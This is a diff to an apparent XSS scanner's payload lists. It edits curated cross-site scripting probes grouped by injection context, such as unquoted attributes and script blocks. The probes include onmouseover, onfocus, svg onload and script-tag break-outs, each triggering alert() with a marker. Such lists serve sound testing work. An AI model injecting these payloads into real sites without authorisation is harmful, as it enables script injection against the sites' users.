@@ -128,8 +128,8 @@ CURATED = {
         ("formaction-break", "' formaction='javascript:alert('__M__')'"),
     ],
     "attr_unquoted": [
-        ("onmouseover", " onmouseover=alert('__M__') "),
-        ("autofocus", " autofocus onfocus=alert('__M__') "),
+        ("onmouseover", "x onmouseover=alert('__M__')"),
+        ("autofocus", "x autofocus onfocus=alert('__M__')"),
         ("break-script", "><script>alert('__M__')</script>"),
         ("break-svg", "><svg onload=alert('__M__')>"),
         ("tab-event", "\tonpointerover=alert('__M__') "),
@@ -402,7 +402,7 @@ REALWORLD_2026 = {
         ("onbeforetoggle", "' onbeforetoggle=alert('__M__') x='"),
     ],
     "attr_unquoted": [
-        ("autofocus-repair", " autofocus onfocus=alert('__M__') x="),
+        ("autofocus-repair", "x autofocus onfocus=alert('__M__') x="),
         ("onformdata", " onformdata=alert('__M__') x="),
     ],
     "script": [
